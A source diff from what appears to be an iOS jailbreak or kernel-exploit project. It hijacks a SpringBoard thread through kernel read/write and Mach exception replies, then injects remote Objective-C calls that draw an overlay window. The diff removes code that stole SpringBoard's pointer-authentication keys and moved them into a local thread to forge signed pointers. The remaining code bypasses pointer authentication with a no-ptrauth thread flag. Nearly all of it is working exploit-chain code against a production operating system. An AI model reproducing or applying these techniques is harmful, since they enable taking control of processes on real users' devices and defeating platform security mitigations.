@@ -123,31 +123,10 @@ enum {
 };
 
 typedef struct {
-    _Atomic int phase;
-    _Atomic uint32_t threadPort;
-    _Atomic uint64_t first;
-    _Atomic uint64_t firstModifier;
-    _Atomic uint64_t second;
-    _Atomic uint64_t secondModifier;
-    _Atomic uint64_t signedFirst;
-    _Atomic uint64_t signedSecond;
-} RCDuoCoopPACContext;
-
-typedef struct {
-    mach_port_t thread;
-    RCDuoCoopPACContext* cooperative;
-    uint64_t kernelThread;
-    BOOL expectDifferent;
-    BOOL cooperativeCreated;
     uint32_t localSharedCacheSlide;
     uint32_t targetSharedCacheSlide;
-} RCDuoPACSigner;
+} RCDuoAddressSpace;
 
-static void RCInitializePACSigner(RCDuoPACSigner* signer);
-static void RCDestroyPACSigner(RCDuoPACSigner* signer);
-static BOOL RCPreparePACSigner(uint64_t selfTask, uint64_t ropKey, uint64_t jopKey, RCDuoPACSigner* signer, NSError** error);
-static BOOL RCExecutePACSigner(RCDuoPACSigner* signer, uint64_t first, uint64_t firstModifier, uint64_t second, uint64_t secondModifier, uint64_t* signedFirst, uint64_t* signedSecond,
-                               NSError** error);
 static void RCDuoHelperExitTrampoline(void* rawResult) {
     atomic_store_explicit(&gRCDuoHelperResult, (int)(uintptr_t)rawResult, memory_order_relaxed);
     atomic_store_explicit(&gRCDuoHelperExited, 1, memory_order_release);
@@ -390,18 +369,6 @@ static BOOL RCExceptionIsInjectedGuard(const RCDuoExceptionMessage* message, uin
     return observed == guardCode || ((observed >> 61) == GUARD_TYPE_MACH_PORT && (observed & UINT64_C(0xffffffff)) == UINT64_C(0xf503));
 }
 
-static uint64_t RCLocalPACIA(uint64_t value, uint64_t modifier) {
-    uint64_t result = value & kDuoUserVAMask;
-    __asm__ volatile("mov x16, %[value]\n"
-                     "mov x17, %[modifier]\n"
-                     ".long 0xdac10230\n"
-                     "mov %[value], x16\n"
-                     : [value] "+r"(result)
-                     : [modifier] "r"(modifier)
-                     : "x16", "x17");
-    return result;
-}
-
 static BOOL RCDyldSlideForAddress(const void* address, intptr_t* slideOut) {
     if (!address || !slideOut) return NO;
     Dl_info info = {0};
@@ -415,30 +382,6 @@ static BOOL RCDyldSlideForAddress(const void* address, intptr_t* slideOut) {
     }
     return NO;
 }
-
-/*
- * A failed signal handler can make every cached proc/thread pointer stale.
- * The old park probe polled thread->machine.user_state after delivery; when
- * SpringBoard rejected the handler and restarted, that read crossed the
- * freed thread's new MTE tag and panicked the kernel.  This proof deliberately
- * has no target read after arming.  Before the first write it verifies the
- * live PACIA0 signal-pointer convention locally and forces the signer through
- * a stop/resume so the sampled target key is loaded by a context switch.
- */
-BOOL krw_duo_pac_self_test(uint64_t* signedValue, NSError** error) {
-    if (!krw_duo_remotecall_milestone_is_supported()) {
-        if (error) *error = RCError(1, @"RemoteCall PAC self-test requires a resolved Duo layout");
-        return NO;
-    }
-    uint64_t value = UINT64_C(0x401);
-    uint64_t signedPointer = RCLocalPACIA(value, UINT64_C(0x7481000000000000));
-    if (signedValue) *signedValue = signedPointer;
-    if ((signedPointer & kDuoUserVAMask) == value && signedPointer != value) return YES;
-    if (error) *error = RCError(69, [NSString stringWithFormat:@"PACIA produced no signature in this process: 0x%016llx", signedPointer]);
-    return NO;
-}
-
-static uint64_t RCBlendDiscriminator(uint32_t flags, uint64_t discriminator);
 
 static BOOL RCSetThreadState(mach_port_t machThread, uint64_t kernelThread, RCDuoThreadState* state, NSError** error) {
     const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
@@ -703,173 +646,10 @@ cleanup:
     return success;
 }
 
-static BOOL RCPrepareCooperativePACSigner(uint64_t selfTask, uint64_t ropKey, uint64_t jopKey, RCDuoPACSigner* signer, NSError** error);
-static BOOL RCExecuteCooperativePACSigner(RCDuoPACSigner* signer, uint64_t first, uint64_t firstModifier, uint64_t second, uint64_t secondModifier, uint64_t* signedFirst, uint64_t* signedSecond,
-                                          NSError** error);
-
-static void RCInitializePACSigner(RCDuoPACSigner* signer) {
-    memset(signer, 0, sizeof(*signer));
-    signer->thread = MACH_PORT_NULL;
-}
-
-static void RCDestroyPACSigner(RCDuoPACSigner* signer) {
-    if (MACH_PORT_VALID(signer->thread)) {
-        kern_return_t kr = thread_terminate(signer->thread);
-        if (kr != KERN_SUCCESS) {
-            /* The cooperative thread has SpringBoard's PAC keys. Do not ask
-             * it to return through app-signed frames when termination is
-             * denied. Demo first restores and closes the kernel socket, then
-             * process exit reclaims this local thread without a user return. */
-            fprintf(stderr, "RC DUO PAC cleanup retained=1 scope=local-process thread_terminate=0x%x\n", kr);
-            return;
-        }
-        mach_port_deallocate(mach_task_self(), signer->thread);
-    } else if (signer->cooperativeCreated) {
-        fprintf(stderr, "RC DUO PAC cleanup retained=1 scope=local-process unpublished_thread=1\n");
-        return;
-    }
-    free(signer->cooperative);
-    RCInitializePACSigner(signer);
-}
-
-static BOOL RCPreparePACSigner(uint64_t selfTask, uint64_t ropKey, uint64_t jopKey, RCDuoPACSigner* signer, NSError** error) {
-    RCInitializePACSigner(signer);
-    return RCPrepareCooperativePACSigner(selfTask, ropKey, jopKey, signer, error);
-}
-
-static BOOL RCExecutePACSigner(RCDuoPACSigner* signer, uint64_t first, uint64_t firstModifier, uint64_t second, uint64_t secondModifier, uint64_t* signedFirst, uint64_t* signedSecond,
-                               NSError** error) {
-    return RCExecuteCooperativePACSigner(signer, first, firstModifier, second, secondModifier, signedFirst, signedSecond, error);
-}
-
-static uint64_t RCBlendDiscriminator(uint32_t flags, uint64_t discriminator) {
-    return ((uint64_t)flags & UINT64_C(0xff000000)) | discriminator;
-}
-
-static void* RCDuoCooperativePACThread(void* rawContext) {
-    RCDuoCoopPACContext* context = rawContext;
-    atomic_store_explicit(&context->threadPort, mach_thread_self(), memory_order_relaxed);
-    atomic_store_explicit(&context->phase, 1, memory_order_release);
-    for (;;) {
-        while (atomic_load_explicit(&context->phase, memory_order_acquire) != 2) __asm__ volatile("yield");
-        uint64_t first = atomic_load_explicit(&context->first, memory_order_relaxed);
-        uint64_t firstModifier = atomic_load_explicit(&context->firstModifier, memory_order_relaxed);
-        uint64_t second = atomic_load_explicit(&context->second, memory_order_relaxed);
-        uint64_t secondModifier = atomic_load_explicit(&context->secondModifier, memory_order_relaxed);
-        __asm__ volatile("mov x16, %[first]\n"
-                         "mov x17, %[firstModifier]\n"
-                         ".long 0xdac10230\n"
-                         "mov %[first], x16\n"
-                         "mov x20, %[second]\n"
-                         "mov x21, %[secondModifier]\n"
-                         ".long 0xdac102b4\n"
-                         "mov %[second], x20\n"
-                         : [first] "+r"(first), [second] "+r"(second)
-                         : [firstModifier] "r"(firstModifier), [secondModifier] "r"(secondModifier)
-                         : "x16", "x17", "x20", "x21");
-        atomic_store_explicit(&context->signedFirst, first, memory_order_relaxed);
-        atomic_store_explicit(&context->signedSecond, second, memory_order_relaxed);
-        atomic_store_explicit(&context->phase, 3, memory_order_release);
-        while (atomic_load_explicit(&context->phase, memory_order_acquire) == 3) __asm__ volatile("yield");
-    }
-}
-
-static BOOL RCPrepareCooperativePACSigner(uint64_t selfTask, uint64_t ropKey, uint64_t jopKey, RCDuoPACSigner* signer, NSError** error) {
-    const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
-    if ((ropKey | jopKey) == 0) {
-        if (error) *error = RCError(56, @"target PAC keys were both zero");
-        return NO;
-    }
-    signer->cooperative = calloc(1, sizeof(*signer->cooperative));
-    if (!signer->cooperative) {
-        if (error) *error = RCError(87, @"cooperative signer context allocation failed");
-        return NO;
-    }
-    pthread_t pthread;
-    int createResult = pthread_create(&pthread, NULL, RCDuoCooperativePACThread, signer->cooperative);
-    if (createResult != 0) {
-        if (error) *error = RCError(87, @"cooperative signer pthread_create failed");
-        return NO;
-    }
-    pthread_detach(pthread);
-    signer->cooperativeCreated = YES;
-    for (unsigned tick = 0; tick < 200; ++tick) {
-        if (atomic_load_explicit(&signer->cooperative->phase, memory_order_acquire) == 1) break;
-        usleep(10000);
-    }
-    signer->thread = atomic_load_explicit(&signer->cooperative->threadPort, memory_order_acquire);
-    if (!MACH_PORT_VALID(signer->thread)) {
-        if (error) *error = RCError(87, @"cooperative signer thread did not publish its port");
-        return NO;
-    }
-    if (!RCResolvePortKobject(selfTask, signer->thread, &signer->kernelThread, error)) return NO;
-    uint64_t originalRopKey = 0;
-    uint64_t verifiedRopKey = 0, verifiedJopKey = 0;
-    if (!RCRead64(signer->kernelThread + o->thread_rop_pid, &originalRopKey, error, @"cooperative signer original ROP key") ||
-        !RCWrite64(signer->kernelThread + o->thread_rop_pid, ropKey, error, @"cooperative signer ROP key") ||
-        !RCWrite64(signer->kernelThread + o->thread_jop_pid, jopKey, error, @"cooperative signer JOP key") ||
-        !RCRead64(signer->kernelThread + o->thread_rop_pid, &verifiedRopKey, error, @"cooperative signer ROP key readback") ||
-        !RCRead64(signer->kernelThread + o->thread_jop_pid, &verifiedJopKey, error, @"cooperative signer JOP key readback") || verifiedRopKey != ropKey || verifiedJopKey != jopKey) {
-        if (error && !*error) *error = RCError(57, @"cooperative signer key readback mismatch");
-        return NO;
-    }
-    /* The PAC keys are loaded on context switch, not by the field stores.
-     * Force one stop/resume after the verified transplant so the helper cannot
-     * accidentally sign with whichever hardware key happened to be live. */
-    kern_return_t switchKR = thread_suspend(signer->thread);
-    if (switchKR != KERN_SUCCESS) {
-        if (error) *error = RCError(159, [NSString stringWithFormat:@"cooperative signer forced switch suspend failed: 0x%x", switchKR]);
-        return NO;
-    }
-    switchKR = thread_resume(signer->thread);
-    if (switchKR != KERN_SUCCESS) {
-        if (error) *error = RCError(159, [NSString stringWithFormat:@"cooperative signer forced switch resume failed: 0x%x", switchKR]);
-        return NO;
-    }
-    signer->expectDifferent = originalRopKey != ropKey;
-    return YES;
-}
-
-static BOOL RCExecuteCooperativePACSigner(RCDuoPACSigner* signer, uint64_t first, uint64_t firstModifier, uint64_t second, uint64_t secondModifier, uint64_t* signedFirst, uint64_t* signedSecond,
-                                          NSError** error) {
-    RCDuoCoopPACContext* context = signer->cooperative;
-    if (!context || !MACH_PORT_VALID(signer->thread) || atomic_load_explicit(&context->phase, memory_order_acquire) != 1) {
-        if (error) *error = RCError(34, @"cooperative PAC signer was not prepared");
-        return NO;
-    }
-    atomic_store_explicit(&context->first, first & kDuoUserVAMask, memory_order_relaxed);
-    atomic_store_explicit(&context->firstModifier, firstModifier, memory_order_relaxed);
-    atomic_store_explicit(&context->second, second & kDuoUserVAMask, memory_order_relaxed);
-    atomic_store_explicit(&context->secondModifier, secondModifier, memory_order_relaxed);
-    atomic_store_explicit(&context->phase, 2, memory_order_release);
-    for (unsigned tick = 0; tick < 1000; ++tick) {
-        if (atomic_load_explicit(&context->phase, memory_order_acquire) == 3) break;
-        usleep(10000);
-    }
-    if (atomic_load_explicit(&context->phase, memory_order_acquire) != 3) {
-        if (error) *error = RCError(58, @"cooperative PAC signer did not complete in ten seconds");
-        return NO;
-    }
-    *signedFirst = atomic_load_explicit(&context->signedFirst, memory_order_acquire);
-    *signedSecond = atomic_load_explicit(&context->signedSecond, memory_order_acquire);
-    uint64_t strippedFirst = first & kDuoUserVAMask;
-    uint64_t strippedSecond = second & kDuoUserVAMask;
-    uint64_t localSecond = RCLocalPACIA(strippedSecond, secondModifier);
-    if ((*signedFirst & kDuoUserVAMask) != strippedFirst || (*signedSecond & kDuoUserVAMask) != strippedSecond || *signedFirst == strippedFirst || *signedSecond == strippedSecond ||
-        (signer->expectDifferent && *signedSecond == localSecond)) {
-        if (error)
-            *error = RCError(58, [NSString stringWithFormat:@"cooperative PAC signature mismatch: first=0x%016llx second=0x%016llx local_second=0x%016llx target_key_diff=%d", *signedFirst,
-                                                            *signedSecond, localSecond, signer->expectDifferent]);
-        return NO;
-    }
-    atomic_store_explicit(&context->phase, 1, memory_order_release);
-    return YES;
-}
-
-static BOOL RCDuoTranslateSharedCacheAddress(RCDuoPACSigner* signer, uint64_t localAddress, BOOL requireImageSlide, uint64_t* targetAddress, NSError** error, NSString* label) {
+static BOOL RCDuoTranslateSharedCacheAddress(RCDuoAddressSpace* space, uint64_t localAddress, BOOL requireImageSlide, uint64_t* targetAddress, NSError** error, NSString* label) {
     uint64_t canonical = localAddress & kDuoUserVAMask;
-    uint32_t localSlide = signer->localSharedCacheSlide;
-    uint32_t targetSlide = signer->targetSharedCacheSlide;
+    uint32_t localSlide = space->localSharedCacheSlide;
+    uint32_t targetSlide = space->targetSharedCacheSlide;
     if (!canonical || localSlide == UINT32_MAX || targetSlide == UINT32_MAX || (localSlide & 0x3fff) != 0 || (targetSlide & 0x3fff) != 0 || canonical < localSlide) {
         if (error) *error = RCError(164, [NSString stringWithFormat:@"invalid shared-cache mapping for %@", label]);
         return NO;
@@ -890,7 +670,7 @@ static BOOL RCDuoTranslateSharedCacheAddress(RCDuoPACSigner* signer, uint64_t lo
     return YES;
 }
 
-static BOOL RCDuoRemoteDispatch(RCDuoPACSigner* signer, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
+static BOOL RCDuoRemoteDispatch(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
                                 uint64_t function, const uint64_t* arguments, NSUInteger argumentCount, const uint64_t* calleeSavedData, NSUInteger calleeSavedCount, uint64_t* result,
                                 krw_log_block_t logger, NSError** error, NSString* label) {
     if (!*pendingActive || !function || argumentCount > 8 || calleeSavedCount > 10) {
@@ -899,29 +679,17 @@ static BOOL RCDuoRemoteDispatch(RCDuoPACSigner* signer, uint64_t targetThread, u
     }
 
     uint64_t targetFunction = 0;
-    if (!RCDuoTranslateSharedCacheAddress(signer, function, YES, &targetFunction, error, label)) {
+    if (!RCDuoTranslateSharedCacheAddress(space, function, YES, &targetFunction, error, label)) {
         return NO;
     }
     RCDuoThreadState state = pending->state;
-    uint64_t signedPC = 0, signedLR = 0;
-    BOOL noPtrauth = (state.flags & RCArmThreadState64NoPtrauth) != 0;
-    if (noPtrauth) {
-        /* The exact x1 kernel's machine-thread flag makes the state converter
-         * copy these canonical values without cross-task PAC authentication.
-         * The callee's own PACIBSP/RETAB pair signs and authenticates the raw
-         * 0x401 LR normally. */
-        signedPC = targetFunction;
-        signedLR = UINT64_C(0x401);
-    } else {
-        uint64_t pcModifier = RCBlendDiscriminator(state.flags, UINT64_C(0x7481000000000000));
-        uint64_t lrModifier = RCBlendDiscriminator(state.flags, UINT64_C(0x77d3000000000000));
-        if (!RCExecutePACSigner(signer, targetFunction, pcModifier, UINT64_C(0x401), lrModifier, &signedPC, &signedLR, error)) {
-            return NO;
-        }
+    if (!(state.flags & RCArmThreadState64NoPtrauth)) {
+        if (error) *error = RCError(168, @"target exception state requires pointer authentication");
+        return NO;
     }
     state.flags &= ~(RCArmThreadState64IBSignedLR | RCArmThreadState64KernelSignedPC | RCArmThreadState64KernelSignedLR);
-    state.pc = signedPC;
-    state.lr = signedLR;
+    state.pc = targetFunction;
+    state.lr = UINT64_C(0x401);
     memset(state.x, 0, 8 * sizeof(state.x[0]));
     for (NSUInteger index = 0; index < argumentCount; ++index) state.x[index] = arguments[index];
     for (NSUInteger index = 0; index < calleeSavedCount; ++index) state.x[19 + index] = calleeSavedData[index];
@@ -944,7 +712,7 @@ static BOOL RCDuoRemoteDispatch(RCDuoPACSigner* signer, uint64_t targetThread, u
     return YES;
 }
 
-static uint64_t RCDuoClass(RCDuoPACSigner* signer, const char* name) {
+static uint64_t RCDuoClass(RCDuoAddressSpace* space, const char* name) {
     static dispatch_once_t once;
     dispatch_once(&once, ^{
       dlopen("/System/Library/Frameworks/Foundation.framework/Foundation", RTLD_NOW);
@@ -952,11 +720,11 @@ static uint64_t RCDuoClass(RCDuoPACSigner* signer, const char* name) {
       dlopen("/System/Library/Frameworks/QuartzCore.framework/QuartzCore", RTLD_NOW);
     });
     uint64_t target = 0;
-    (void)RCDuoTranslateSharedCacheAddress(signer, (uint64_t)(uintptr_t)objc_getClass(name), NO, &target, NULL, [NSString stringWithFormat:@"class:%s", name]);
+    (void)RCDuoTranslateSharedCacheAddress(space, (uint64_t)(uintptr_t)objc_getClass(name), NO, &target, NULL, [NSString stringWithFormat:@"class:%s", name]);
     return target;
 }
 
-static uint64_t RCDuoSelector(RCDuoPACSigner* signer, const char* name) {
+static uint64_t RCDuoSelector(RCDuoAddressSpace* space, const char* name) {
     union {
         SEL selector;
         uintptr_t raw;
@@ -964,21 +732,21 @@ static uint64_t RCDuoSelector(RCDuoPACSigner* signer, const char* name) {
         .selector = sel_registerName(name),
     };
     uint64_t target = 0;
-    (void)RCDuoTranslateSharedCacheAddress(signer, value.raw, NO, &target, NULL, [NSString stringWithFormat:@"selector:%s", name]);
+    (void)RCDuoTranslateSharedCacheAddress(space, value.raw, NO, &target, NULL, [NSString stringWithFormat:@"selector:%s", name]);
     return target;
 }
 
-static BOOL RCDuoRemoteMessage(RCDuoPACSigner* signer, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
+static BOOL RCDuoRemoteMessage(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
                                uint64_t objcMsgSend, uint64_t receiver, const char* selector, NSUInteger argumentCount, uint64_t a1, uint64_t a2, uint64_t a3, uint64_t a4, uint64_t* result,
                                krw_log_block_t logger, NSError** error) {
     uint64_t arguments[6] = {
-        receiver, RCDuoSelector(signer, selector), a1, a2, a3, a4,
+        receiver, RCDuoSelector(space, selector), a1, a2, a3, a4,
     };
     if (!arguments[1]) {
         if (error) *error = RCError(165, [NSString stringWithFormat:@"selector translation failed for %s", selector]);
         return NO;
     }
-    return RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, arguments, 2 + argumentCount, NULL, 0, result, logger, error,
+    return RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, arguments, 2 + argumentCount, NULL, 0, result, logger, error,
                                [NSString stringWithFormat:@"objc:%s", selector]);
 }
 
@@ -997,13 +765,13 @@ static BOOL RCDuoEnableNoPtrauthThreadState(uint64_t targetThread, uint64_t orig
     return YES;
 }
 
-static BOOL RCDuoRunOverlay(RCDuoPACSigner* signer, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
+static BOOL RCDuoRunOverlay(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
                             krw_log_block_t logger, NSError** error) {
     uint64_t objcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_msgSend");
     uint64_t difftimeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
-    uint64_t appClass = RCDuoClass(signer, "UIApplication");
-    uint64_t windowClass = RCDuoClass(signer, "UIWindow");
-    uint64_t colorClass = RCDuoClass(signer, "UIColor");
+    uint64_t appClass = RCDuoClass(space, "UIApplication");
+    uint64_t windowClass = RCDuoClass(space, "UIWindow");
+    uint64_t colorClass = RCDuoClass(space, "UIColor");
     if (!objcMsgSend || !difftimeFn || !appClass || !windowClass || !colorClass) {
         if (error) *error = RCError(164, @"SpringBoard overlay symbols were unavailable");
         return NO;
@@ -1012,7 +780,7 @@ static BOOL RCDuoRunOverlay(RCDuoPACSigner* signer, uint64_t targetThread, uint6
     uint64_t app = 0, windows = 0, host = 0, scene = 0;
     uint64_t window = 0, color = 0;
 #define RC_MESSAGE(receiver, selector, count, a1, output) \
-    RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, receiver, selector, count, a1, 0, 0, 0, output, logger, error)
+    RCDuoRemoteMessage(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, receiver, selector, count, a1, 0, 0, 0, output, logger, error)
     if (!RC_MESSAGE(appClass, "sharedApplication", 0, 0, &app) || !RC_MESSAGE(app, "windows", 0, 0, &windows) || !RC_MESSAGE(windows, "firstObject", 0, 0, &host) ||
         !RC_MESSAGE(host, "windowScene", 0, 0, &scene) || !scene || !RC_MESSAGE(windowClass, "alloc", 0, 0, &window) || !RC_MESSAGE(window, "initWithWindowScene:", 1, scene, &window) || !window ||
         !RC_MESSAGE(colorClass, "systemIndigoColor", 0, 0, &color) || !color || !RC_MESSAGE(window, "setBackgroundColor:", 1, color, NULL) ||
@@ -1025,9 +793,9 @@ static BOOL RCDuoRunOverlay(RCDuoPACSigner* signer, uint64_t targetThread, uint6
     /* difftime returns the window level in floating-point register d0.
      * The following Objective-C call consumes that value without changing it. */
     uint64_t arguments[2] = {1000000, 0};
-    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, difftimeFn, arguments, 2, NULL, 0, NULL, logger, error, @"window-level") ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, window, "setWindowLevel:", 0, 0, 0, 0, 0, NULL, logger, error) ||
-        !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, window, "setHidden:", 1, 0, 0, 0, 0, NULL, logger, error)) {
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, difftimeFn, arguments, 2, NULL, 0, NULL, logger, error, @"window-level") ||
+        !RCDuoRemoteMessage(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, window, "setWindowLevel:", 0, 0, 0, 0, 0, NULL, logger, error) ||
+        !RCDuoRemoteMessage(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, window, "setHidden:", 1, 0, 0, 0, 0, NULL, logger, error)) {
         return NO;
     }
     RCLog(logger, @"RC DUO CALL overlay=PASS window=0x%016llx color=indigo", window);
@@ -1042,9 +810,6 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         if (error) *error = RCError(1, @"RemoteCall requires a resolved Duo layout");
         return NO;
     }
-    // An arm64 slice can execute PACIA as a no-op on this device. Reject it
-    // before touching the target, even if a future carrier clears the gate.
-    if (!krw_duo_pac_self_test(NULL, error)) return NO;
     if (!krw_is_ready()) {
         if (error) *error = RCError(2, @"KRW is not initialized");
         return NO;
@@ -1073,7 +838,6 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     uint32_t targetCtid = 0;
     uint32_t selfSharedCacheSlide = 0, targetSharedCacheSlide = 0;
     uint64_t dummyThread = 0, dummyTro = 0;
-    uint64_t targetRopKey = 0, targetJopKey = 0;
     uint64_t targetOriginalOptions = 0;
     uint64_t targetOriginalMachineFlagsWord = 0;
     uint64_t originalActionsPointer = 0;
@@ -1095,8 +859,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     BOOL targetParked = NO;
     BOOL postTargetQuiesced = NO;
     BOOL targetNoPtrauthEnabled = NO;
-    RCDuoPACSigner pacSigner;
-    RCInitializePACSigner(&pacSigner);
+    RCDuoAddressSpace addressSpace = {0};
     RCDuoExceptionMessage firstException = {0};
     RCDuoExceptionMessage returnException = {0};
     BOOL success = NO;
@@ -1133,8 +896,6 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     if (!RCReadPointer(targetTro + o->thread_ro_owner, &troOwner, &operationError, @"thread_ro owner") || !RCReadPointer(targetTro + o->thread_ro_proc, &troProc, &operationError, @"thread_ro proc") ||
         !RCReadPointer(targetTro + o->thread_ro_task, &troTask, &operationError, @"thread_ro task") ||
         !RCRead64(targetTro + o->thread_ro_exc_actions, &originalActionsPointer, &operationError, @"thread_ro exception actions") ||
-        !RCRead64(targetThread + o->thread_rop_pid, &targetRopKey, &operationError, @"target ROP key") ||
-        !RCRead64(targetThread + o->thread_jop_pid, &targetJopKey, &operationError, @"target JOP key") ||
         !RCRead64(targetThread + o->thread_options, &targetOriginalOptions, &operationError, @"target original thread options") ||
         !RCRead64(targetThread + o->thread_machine_flags, &targetOriginalMachineFlagsWord, &operationError, @"target original machine flags") || troOwner != targetThread || troProc != targetProc ||
         troTask != targetTask || targetPrev != targetListHead || targetCtid == 0) {
@@ -1153,10 +914,6 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
          * persistent x1 state-mode bit is the provenance marker that lets the
          * next launch safely replace that stale action through XNU. */
         inheritedStaleActions = YES;
-    }
-    if ((targetRopKey | targetJopKey) == 0) {
-        operationError = RCError(60, @"target PAC keys were both zero");
-        goto cleanup;
     }
     if (targetOriginalOptions & RCThreadInMachException) {
         operationError = RCError(109, @"target thread was already handling a Mach exception");
@@ -1245,15 +1002,11 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         operationError = RCError(45, [NSString stringWithFormat:@"local shared-cache slide mismatch: dyld=0x%llx task=0x%x", (uint64_t)getpidSlide, selfSharedCacheSlide]);
         goto cleanup;
     }
-    if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey, &pacSigner, &operationError)) {
-        goto cleanup;
-    }
-    pacSigner.localSharedCacheSlide = selfSharedCacheSlide;
-    pacSigner.targetSharedCacheSlide = targetSharedCacheSlide;
+    addressSpace.localSharedCacheSlide = selfSharedCacheSlide;
+    addressSpace.targetSharedCacheSlide = targetSharedCacheSlide;
     uint64_t targetGetpid = 0;
-    if (!RCDuoTranslateSharedCacheAddress(&pacSigner, (uint64_t)(uintptr_t)getpidSymbol, YES, &targetGetpid, &operationError, @"getpid")) goto cleanup;
-    RCLog(logger, @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx", pacSigner.kernelThread, selfSharedCacheSlide,
-          targetSharedCacheSlide, targetGetpid);
+    if (!RCDuoTranslateSharedCacheAddress(&addressSpace, (uint64_t)(uintptr_t)getpidSymbol, YES, &targetGetpid, &operationError, @"getpid")) goto cleanup;
+    RCLog(logger, @"RC DUO ADDRESS_MAP self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx", selfSharedCacheSlide, targetSharedCacheSlide, targetGetpid);
 
     /* ForceQuit's session model disables cross-task pointer authentication
      * before the first exception. On this exact arm64e.x1 kernel, both state
@@ -1267,8 +1020,8 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
 
     // Cyanide clears MP_FATAL/MP_CORPSE before it arms any thread, so this is
     // intentionally an exact (potentially decreasing) update. Preserve the
-    // neighboring task field and mutate SpringBoard only after the signer,
-    // dummy thread, and exception port are all prepared.
+    // neighboring task field and mutate SpringBoard only after address
+    // translation, the dummy thread, and the exception port are ready.
     guardPatched = YES;
     if (!RCWrite64(guardWordAddress, deliverGuardWord, &operationError, @"task_exc_guard delivery")) goto cleanup;
     uint64_t guardReadback = 0;
@@ -1336,21 +1089,11 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     }
 
     RCDuoThreadState callState = firstException.state;
-    uint64_t signedPC = 0, signedLR = 0;
-    BOOL noPtrauthDispatch = (callState.flags & RCArmThreadState64NoPtrauth) != 0;
-    if (noPtrauthDispatch) {
-        signedPC = targetGetpid;
-        signedLR = UINT64_C(0x401);
-    } else {
-        uint64_t pcModifier = RCBlendDiscriminator(callState.flags, UINT64_C(0x7481000000000000));
-        uint64_t lrModifier = RCBlendDiscriminator(callState.flags, UINT64_C(0x77d3000000000000));
-        if (!RCExecutePACSigner(&pacSigner, targetGetpid, pcModifier, UINT64_C(0x401), lrModifier, &signedPC, &signedLR, &operationError)) goto cleanup;
-    }
     callState.flags &= ~(RCArmThreadState64IBSignedLR | RCArmThreadState64KernelSignedPC | RCArmThreadState64KernelSignedLR);
-    callState.pc = signedPC;
-    callState.lr = signedLR;
+    callState.pc = targetGetpid;
+    callState.lr = UINT64_C(0x401);
     if (!RCPrepareCrossProcessExceptionReply(targetThread, targetOriginalOptions, @"dispatch", logger, &operationError)) goto cleanup;
-    RCLog(logger, @"RC DUO DISPATCH mode=%@ pc=0x%016llx lr=0x%016llx post_trap_krw=options-clear", noPtrauthDispatch ? @"no-ptrauth" : @"signed", signedPC, signedLR);
+    RCLog(logger, @"RC DUO DISPATCH mode=no-ptrauth pc=0x%016llx lr=0x401 post_trap_krw=options-clear", targetGetpid);
     memset(callState.x, 0, 8 * sizeof(callState.x[0]));
     if (!RCReplyException(&firstException, &callState, &operationError, @"SpringBoard getpid")) goto cleanup;
     firstExceptionReplied = YES;
@@ -1370,7 +1113,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     BOOL overlayPassed = NO;
     RCDuoThreadState phaseOriginalState = firstException.state;
     if (validReturnTrap && observedPID == springBoardPID) {
-        overlayPassed = RCDuoRunOverlay(&pacSigner, targetThread, targetOriginalOptions, exceptionPort, &returnException, &pendingActive, logger, &operationError);
+        overlayPassed = RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &returnException, &pendingActive, logger, &operationError);
     } else if (!operationError) {
         operationError = RCError(46, [NSString stringWithFormat:@"remote getpid preflight returned %d, expected %d", observedPID, springBoardPID]);
     }
@@ -1579,7 +1322,7 @@ cleanup:
         }
     }
     BOOL helperReleaseSafe = postTargetQuiesced;
